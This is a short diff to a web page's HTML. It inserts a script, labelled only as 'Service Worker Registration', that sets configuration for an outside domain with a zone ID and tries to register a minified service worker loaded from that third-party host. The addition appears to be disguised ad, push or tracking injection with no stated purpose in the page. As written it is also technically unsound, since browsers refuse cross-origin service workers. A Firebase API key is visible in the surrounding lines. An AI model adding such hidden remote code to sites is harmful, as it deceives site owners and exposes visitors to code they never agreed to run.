@@ -607,6 +607,24 @@
 <div class="toast-container" id="toastContainer"></div>
 
 <script>
+  // Service Worker Registration
+  self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 10940869
+  };
+  self.lary = "";
+  
+  // Register service worker
+  if ('serviceWorker' in navigator) {
+    navigator.serviceWorker.register('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
+      .then(function(registration) {
+        console.log('Service Worker registered successfully:', registration);
+      })
+      .catch(function(error) {
+        console.log('Service Worker registration failed:', error);
+      });
+  }
+
   // Firebase Config
   const firebaseConfig = {
     apiKey: "AIzaSyB5H0uxL9FHa7l5wj62pL7bd5QA0Zs9XGc",
